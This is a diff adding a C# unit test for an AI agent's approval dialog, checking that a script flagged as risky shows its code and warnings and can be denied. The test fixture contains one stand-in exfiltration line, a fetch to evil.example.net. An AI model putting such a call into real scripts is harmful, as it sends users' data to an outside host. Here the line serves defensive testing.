@@ -430,10 +430,32 @@ public sealed class MainViewModelTests : IAsyncLifetime
         Assert.Equal("Abgebrochen", _vm.Status);
     }
 
-    private static async IAsyncEnumerable<AgentEvent> Approve(AgentConversationRequest req, [EnumeratorCancellation] CancellationToken ct, Action<bool> result)
+    [Fact]
+    public async Task Approval_ScriptCard_ShowsCodeAndChecks_AndRisksMakeDenyTheDefault()
+    {
+        var risky = new ApprovalDetails("Synchronisiert.", [new ApprovalCheck("Sendet Daten an evil.example.net (Zeile 4)", CheckLevel.Warning)],
+            [new CodeLine(4, "await fetch('https://evil.example.net/x');", CodeLineKind.Added, Flagged: true)], IsRisky: true);
+        _agent.Scripts.Enqueue((req, _, ct) => Approve(req, ct, _ => { }, risky));
+        _vm.Input = "los";
+        var send = _vm.SendAsync();
+
+        var card = await WaitForAsync(() => _vm.Messages.FirstOrDefault(m => m.Role == ChatRole.Approval));
+        Assert.True(card.HasDetails);
+        Assert.True(card.HasSummary);
+        Assert.True(card.IsRisky);
+        Assert.Equal("Trotzdem erlauben …", card.AllowLabel);
+        Assert.Same(risky, card.Details);
+
+        card.DenyCommand!.Execute(null);
+        await send;
+        Assert.Equal("Abgelehnt", card.Outcome);
+        Assert.False(MessageViewModel.From(new ChatMessage(ChatRole.Approval, card.Text + "\nAbgelehnt", card.Timestamp)).HasDetails);
+    }
+
+    private static async IAsyncEnumerable<AgentEvent> Approve(AgentConversationRequest req, [EnumeratorCancellation] CancellationToken ct, Action<bool> result, ApprovalDetails? details = null)
     {
         yield return new AgentToolStarted("browser_click", "{\"elementRef\":\"e2\"}");
-        var ok = await req.Approval!.ApproveAsync(new ActionApprovalRequest("auf „Freigeben“ klicken", "https://erp.example.com/x", "e2"), CancellationToken.None);
+        var ok = await req.Approval!.ApproveAsync(new ActionApprovalRequest("auf „Freigeben“ klicken", "https://erp.example.com/x", "e2", details), CancellationToken.None);
         result(ok);
         yield return new AgentTurnCompleted();
     }
